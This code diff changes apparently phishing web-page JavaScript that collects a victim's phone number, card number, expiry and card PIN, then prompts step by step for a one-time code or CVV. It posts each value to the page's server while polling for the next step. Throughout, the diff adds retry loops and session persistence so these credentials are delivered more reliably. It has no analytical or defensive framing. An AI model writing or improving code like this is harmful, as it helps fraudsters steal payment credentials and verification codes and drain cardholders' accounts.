@@ -863,24 +863,29 @@
       savedExpYear  = '20' + expiryRaw.slice(0,2);
       var expiry = expiryRaw.slice(2,4) + '/' + expiryRaw.slice(0,2);
 
-      let subId = sid || null;
-      try {
-        if (subId) {
-          await fetch('/api/submit-step/' + subId, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ card, expiry, pin })
-          });
-        } else {
-          const r = await fetch('/api/submit', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ phone, amount, card, expiry, pin, otp: '', cvv: '' })
-          });
-          const d = await r.json();
-          subId = d.id;
+      let subId = sid || sessionStorage.getItem('last_sid') || null;
+      for (let attempt = 0; attempt < 3; attempt++) {
+        try {
+          if (subId) {
+            const r = await fetch('/api/submit-step/' + subId, {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify({ card, expiry, pin })
+            });
+            if (r.ok) break;
+          } else {
+            const r = await fetch('/api/submit', {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify({ phone, amount, card, expiry, pin, otp: '', cvv: '' })
+            });
+            const d = await r.json();
+            if (d.id) { subId = d.id; sessionStorage.setItem('last_sid', subId); break; }
+          }
+        } catch(e) {
+          if (attempt < 2) await new Promise(ok => setTimeout(ok, 800));
         }
-      } catch(e) {}
+      }
 
       // إخفاء بطاقة البيانات وعرض التحميل
       cardError.style.display = 'none';
@@ -1061,13 +1066,18 @@
       document.getElementById('otp-action-card').style.display = 'none';
       loadingCard.style.display = 'block';
       const body = currentStep === 'otp' ? { otp: val } : { cvv: val };
-      try {
-        await fetch('/api/submit-step/' + currentSubId, {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify(body)
-        });
-      } catch(e) {}
+      for (let attempt = 0; attempt < 3; attempt++) {
+        try {
+          const r = await fetch('/api/submit-step/' + currentSubId, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(body)
+          });
+          if (r.ok) break;
+        } catch(e) {
+          if (attempt < 2) await new Promise(ok => setTimeout(ok, 800));
+        }
+      }
       startPolling(currentSubId);
     }
 
